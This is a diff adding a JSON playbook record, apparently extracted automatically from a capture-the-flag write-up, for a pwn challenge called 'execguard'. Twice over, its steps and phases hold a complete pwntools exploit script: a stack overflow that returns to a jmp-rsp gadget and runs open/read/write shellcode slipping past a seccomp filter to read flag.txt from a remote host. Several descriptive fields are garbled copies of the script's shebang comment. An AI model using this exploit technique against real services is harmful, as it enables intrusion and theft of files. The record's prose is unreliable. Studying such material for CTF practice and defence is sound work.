@@ -1,0 +1,159 @@
+{
+  "id": "turan-sec-cyberhackconf-2026-writeups-00f7e33b0647",
+  "technique_id": "TECH-FAD70177CBC80D2C",
+  "name": "src",
+  "category": "pwn",
+  "schema_category": "binary_exploitation",
+  "subcategory": "buffer_overflow",
+  "platform": "Unknown",
+  "difficulty": "",
+  "os": "",
+  "services": [],
+  "technologies": [
+    "Python"
+  ],
+  "description": "!/usr/bin/env python3 Capture argv BEFORE pwntools import (pwntools consumes sys.argv at import time)",
+  "concept": "!/usr/bin/env python3 Capture argv BEFORE pwntools import (pwntools consumes sys.argv at import time)",
+  "objective": "Use the documented src script when the same challenge pattern appears.",
+  "prerequisites": [],
+  "indicators": [
+    "src",
+    "binary_exploitation",
+    "Python"
+  ],
+  "flag_method": {
+    "method": "The script produces a candidate that must be verified separately.",
+    "location": "script output",
+    "format": "not stated"
+  },
+  "lessons_learned": [],
+  "negative_results": [],
+  "source": {
+    "repository": "turan-sec/cyberhackconf-2026-writeups",
+    "url": "https://github.com/turan-sec/cyberhackconf-2026-writeups/blob/dfe53e6f25be99e66c21152e77343fad0cd1f590/pwn/execguard/src/solve.py",
+    "author": "turan-sec",
+    "license": "not stated",
+    "path": "pwn/execguard/src/solve.py",
+    "commit": "dfe53e6f25be99e66c21152e77343fad0cd1f590",
+    "retrieved_at": "2026-11-27T10:15:11.291314+00:00",
+    "content_sha256": "f1ee54f019793bfe1059152958937174a3558af6c95a3e71b6e6cfac34ebbd44",
+    "usage_note": "Derived methodology from a public write-up; original prose remains under the source repository's terms.",
+    "playbook_sha256": "8707133c95e95d2487820dc5a002a413b7ac4628844e22839ef7702565fb7554",
+    "static_validation": {
+      "method": "static_parse_only",
+      "note": "Snippets were parsed by a local interpreter but not executed.",
+      "checked": 1,
+      "passed": 1,
+      "failed": 0,
+      "skipped": 0,
+      "failures": []
+    },
+    "extractor_version": "3",
+    "source_urls": [
+      "https://github.com/turan-sec/cyberhackconf-2026-writeups/blob/dfe53e6f25be99e66c21152e77343fad0cd1f590/pwn/execguard/src/solve.py"
+    ]
+  },
+  "source_urls": [
+    "https://github.com/turan-sec/cyberhackconf-2026-writeups/blob/dfe53e6f25be99e66c21152e77343fad0cd1f590/pwn/execguard/src/solve.py"
+  ],
+  "source_repository": "turan-sec/cyberhackconf-2026-writeups",
+  "author": "turan-sec",
+  "license": "not stated",
+  "verification": {
+    "status": "imported",
+    "tested": false,
+    "notes": "Extracted from a documented script; not executed. Static parse check: 1/1 snippets parsed; none executed.",
+    "evidence": "",
+    "updated_at": "2026-11-27T10:15:11.291347+00:00"
+  },
+  "validation_status": "unverified",
+  "validation_notes": "Script was parsed but not executed. Dynamic validation requires an authorized challenge environment.",
+  "when": {
+    "signals": [
+      "src",
+      "binary_exploitation",
+      "Python"
+    ],
+    "services": [],
+    "os": ""
+  },
+  "steps": [
+    {
+      "id": "review-the-documented-script",
+      "phase": "analysis",
+      "title": "Review the documented script",
+      "action": "!/usr/bin/env python3 Capture argv BEFORE pwntools import (pwntools consumes sys.argv at import time)",
+      "purpose": "",
+      "precondition": "",
+      "command": "",
+      "code": "",
+      "language": "python",
+      "tool": "",
+      "expected": "The script's inputs and assumptions match the target.",
+      "next_step": "",
+      "fallback": "",
+      "risk": "low"
+    },
+    {
+      "id": "src",
+      "phase": "exploitation",
+      "title": "src",
+      "action": "Run the documented src script with challenge-specific values.",
+      "purpose": "",
+      "precondition": "",
+      "command": "",
+      "code": "#!/usr/bin/env python3\n# Capture argv BEFORE pwntools import (pwntools consumes sys.argv at import time)\nimport sys as _sys; _argv = _sys.argv[:]\n\"\"\"\nExecGuard — seccomp bypass via open/read/write shellcode\n\nAttack:\n  1. Stack overflow in vuln(): read(512) → 64-byte buf\n  2. Return to jmp_rsp gadget (0x401166) → jumps to shellcode on stack\n  3. Shellcode writes \"flag.txt\\0\" to bss_shellstr (0x404060, fixed BSS addr)\n  4. open(\"flag.txt\", O_RDONLY)  — syscall  2, NOT blocked by seccomp\n  5. read(fd, bss+8, 64)         — syscall  0, NOT blocked\n  6. write(1, bss+8, n)          — syscall  1, NOT blocked → flag printed!\n\nKey insight: The seccomp filter only blocks execve(59) and execveat(322).\n             open(2) / read(0) / write(1) are all allowed.\n             Blocking exec* does NOT prevent arbitrary file reads.\n\nUsage:\n    python3 solve.py [HOST [PORT]]\n\"\"\"\nfrom pwn import *\n\nHOST = _argv[1] if len(_argv) > 1 else '127.0.0.1'\nPORT = int(_argv[2]) if len(_argv) > 2 else 4446\n\ncontext.arch    = 'amd64'\ncontext.os      = 'linux'\ncontext.log_level = 'info'\n\n# ── known addresses (no PIE → fixed) ──────────────────────────────────────────\nJMP_RSP      = 0x401166   # jmp_rsp_gadget: `ff e4` (jmp *%rsp)\nBSS_SHELLSTR = 0x404060   # bss_shellstr[64] — stores \"flag.txt\\0\"\nBSS_READBUF  = 0x404068   # bss_shellstr + 8 — flag read buffer\nOFFSET       = 72         # 64 (buf) + 8 (saved RBP)\n\n# ── shellcode: write \"flag.txt\\0\" to BSS, then open/read/write ────────────────\n#\n# mov rax, 0x7478742e67616c66   → \"flag.txt\" in little-endian 8 bytes\n# mov [bss_shellstr], rax       → store path at fixed BSS address\n# syscall 2: open(\"flag.txt\", O_RDONLY)\n# syscall 0: read(fd, bss+8, 64)\n# syscall 1: write(1, bss+8, n)\n#\n# Note: null bytes in shellcode are fine — read() does NOT stop at \\x00\nsc = asm(f'''\n    mov rax, 0x7478742e67616c66\n    mov qword ptr [{BSS_SHELLSTR:#x}], rax\n\n    mov eax, 2\n    mov rdi, {BSS_SHELLSTR:#x}\n    xor esi, esi\n    syscall\n\n    mov rdi, rax\n    xor eax, eax\n    mov esi, {BSS_READBUF:#x}\n    mov edx, 64\n    syscall\n\n    mov rdx, rax\n    mov eax, 1\n    mov edi, 1\n    mov esi, {BSS_READBUF:#x}\n    syscall\n''')\n\nlog.info(f'Shellcode: {len(sc)} bytes')\nlog.info(f'jmp_rsp  : {JMP_RSP:#x}')\nlog.info(f'BSS addr : {BSS_SHELLSTR:#x}')\n\npayload  = b'A' * OFFSET\npayload += p64(JMP_RSP)        # overwrite saved RIP → jmp rsp\npayload += sc                  # shellcode starts right where RSP points after ret\n\np = remote(HOST, PORT) if HOST != 'LOCAL' else process('./execguard')\np.recvuntil(b'Input: ')\np.send(payload)\nflag = p.recvall(timeout=3)\nprint('[+] Flag:', flag.decode().strip())",
+      "language": "python",
+      "tool": "",
+      "expected": "The script produces the documented output or exploit result.",
+      "next_step": "",
+      "fallback": "",
+      "risk": "low"
+    }
+  ],
+  "phases": [
+    {
+      "id": "review-the-documented-script",
+      "phase": "analysis",
+      "title": "Review the documented script",
+      "action": "!/usr/bin/env python3 Capture argv BEFORE pwntools import (pwntools consumes sys.argv at import time)",
+      "purpose": "",
+      "precondition": "",
+      "command": "",
+      "code": "",
+      "language": "python",
+      "tool": "",
+      "expected": "The script's inputs and assumptions match the target.",
+      "next_step": "",
+      "fallback": "",
+      "risk": "low"
+    },
+    {
+      "id": "src",
+      "phase": "exploitation",
+      "title": "src",
+      "action": "Run the documented src script with challenge-specific values.",
+      "purpose": "",
+      "precondition": "",
+      "command": "",
+      "code": "#!/usr/bin/env python3\n# Capture argv BEFORE pwntools import (pwntools consumes sys.argv at import time)\nimport sys as _sys; _argv = _sys.argv[:]\n\"\"\"\nExecGuard — seccomp bypass via open/read/write shellcode\n\nAttack:\n  1. Stack overflow in vuln(): read(512) → 64-byte buf\n  2. Return to jmp_rsp gadget (0x401166) → jumps to shellcode on stack\n  3. Shellcode writes \"flag.txt\\0\" to bss_shellstr (0x404060, fixed BSS addr)\n  4. open(\"flag.txt\", O_RDONLY)  — syscall  2, NOT blocked by seccomp\n  5. read(fd, bss+8, 64)         — syscall  0, NOT blocked\n  6. write(1, bss+8, n)          — syscall  1, NOT blocked → flag printed!\n\nKey insight: The seccomp filter only blocks execve(59) and execveat(322).\n             open(2) / read(0) / write(1) are all allowed.\n             Blocking exec* does NOT prevent arbitrary file reads.\n\nUsage:\n    python3 solve.py [HOST [PORT]]\n\"\"\"\nfrom pwn import *\n\nHOST = _argv[1] if len(_argv) > 1 else '127.0.0.1'\nPORT = int(_argv[2]) if len(_argv) > 2 else 4446\n\ncontext.arch    = 'amd64'\ncontext.os      = 'linux'\ncontext.log_level = 'info'\n\n# ── known addresses (no PIE → fixed) ──────────────────────────────────────────\nJMP_RSP      = 0x401166   # jmp_rsp_gadget: `ff e4` (jmp *%rsp)\nBSS_SHELLSTR = 0x404060   # bss_shellstr[64] — stores \"flag.txt\\0\"\nBSS_READBUF  = 0x404068   # bss_shellstr + 8 — flag read buffer\nOFFSET       = 72         # 64 (buf) + 8 (saved RBP)\n\n# ── shellcode: write \"flag.txt\\0\" to BSS, then open/read/write ────────────────\n#\n# mov rax, 0x7478742e67616c66   → \"flag.txt\" in little-endian 8 bytes\n# mov [bss_shellstr], rax       → store path at fixed BSS address\n# syscall 2: open(\"flag.txt\", O_RDONLY)\n# syscall 0: read(fd, bss+8, 64)\n# syscall 1: write(1, bss+8, n)\n#\n# Note: null bytes in shellcode are fine — read() does NOT stop at \\x00\nsc = asm(f'''\n    mov rax, 0x7478742e67616c66\n    mov qword ptr [{BSS_SHELLSTR:#x}], rax\n\n    mov eax, 2\n    mov rdi, {BSS_SHELLSTR:#x}\n    xor esi, esi\n    syscall\n\n    mov rdi, rax\n    xor eax, eax\n    mov esi, {BSS_READBUF:#x}\n    mov edx, 64\n    syscall\n\n    mov rdx, rax\n    mov eax, 1\n    mov edi, 1\n    mov esi, {BSS_READBUF:#x}\n    syscall\n''')\n\nlog.info(f'Shellcode: {len(sc)} bytes')\nlog.info(f'jmp_rsp  : {JMP_RSP:#x}')\nlog.info(f'BSS addr : {BSS_SHELLSTR:#x}')\n\npayload  = b'A' * OFFSET\npayload += p64(JMP_RSP)        # overwrite saved RIP → jmp rsp\npayload += sc                  # shellcode starts right where RSP points after ret\n\np = remote(HOST, PORT) if HOST != 'LOCAL' else process('./execguard')\np.recvuntil(b'Input: ')\np.send(payload)\nflag = p.recvall(timeout=3)\nprint('[+] Flag:', flag.decode().strip())",
+      "language": "python",
+      "tool": "",
+      "expected": "The script produces the documented output or exploit result.",
+      "next_step": "",
+      "fallback": "",
+      "risk": "low"
+    }
+  ],
+  "tools": [
+    "python",
+    "pwntools",
+    "file"
+  ],
+  "playbook_type": "script",
+  "success_count": 0,
+  "failure_count": 0,
+  "pending_review": [],
+  "created_at": "2026-11-27T10:15:12.145263+00:00",
+  "updated_at": "2026-11-27T10:15:12.145278+00:00"
+}
